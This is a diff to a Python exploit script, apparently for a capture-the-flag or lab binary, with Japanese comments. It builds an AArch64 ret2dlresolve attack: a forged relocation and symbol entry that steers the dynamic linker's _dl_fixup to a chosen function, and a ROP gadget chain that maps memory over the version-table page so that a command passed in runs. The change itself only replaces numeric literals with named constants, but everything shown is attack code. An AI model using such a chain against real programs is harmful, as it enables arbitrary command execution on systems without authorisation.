@@ -8,6 +8,9 @@ __NR_MMAP = 222
 R_AARCH64_JUMP_SLOT = 1026
 PROT_READ_WRITE = 3
 MAP_PRIVATE_ANON_FIXED = 0x32
+STAGE_BUF_SIZE = 1024
+RESOLVED_GOT_OFF = 0x300   # stage[0x300:0x308] を _dl_fixup の解決値書き込み先に使う（T161）
+VERSYM_MMAP_LEN = 0x2000   # DT_VERSYM + 2*sym_index がページ境界を跨いでも覆える 2 ページ分
 
 
 def _find_dl_layout(stage: int, rela_plt: int, dynsym: int, got2: int, cmd_len: int):
@@ -45,9 +48,9 @@ def _build_dl_stage_and_chain(elf: ELF, layout: dict, cmd: bytes) -> tuple[bytes
     versym = elf.get_section_by_name(".gnu.version").header.sh_addr
     plt0 = elf.get_section_by_name(".plt").header.sh_addr
 
-    payload = bytearray(1024)
+    payload = bytearray(STAGE_BUF_SIZE)
     o = layout["rela_off"]
-    payload[o:o + 8] = p64(stage + 0x300)                       # 解決結果の書き込み先
+    payload[o:o + 8] = p64(stage + RESOLVED_GOT_OFF)             # 解決結果の書き込み先
     payload[o + 8:o + 16] = p64((layout["sym_index"] << 32) | R_AARCH64_JUMP_SLOT)
     s = layout["sym_off"]
     payload[s:s + 4] = p32(stage + layout["name_off"] - dynstr)  # st_name は .dynstr 相対
@@ -58,7 +61,7 @@ def _build_dl_stage_and_chain(elf: ELF, layout: dict, cmd: bytes) -> tuple[bytes
 
     versym_page = (versym + layout["sym_index"] * 2) & ~0xFFF
     chain  = p64(S["gadget_set_x0"]) + p64(versym_page)          # 未マップの穴を埋める
-    chain += p64(S["gadget_set_x1"]) + p64(0x2000)
+    chain += p64(S["gadget_set_x1"]) + p64(VERSYM_MMAP_LEN)
     chain += p64(S["gadget_set_x2"]) + p64(PROT_READ_WRITE)
     chain += p64(S["gadget_set_x3"]) + p64(MAP_PRIVATE_ANON_FIXED)
     chain += p64(S["gadget_set_x4"]) + p64(0xFFFFFFFFFFFFFFFF)
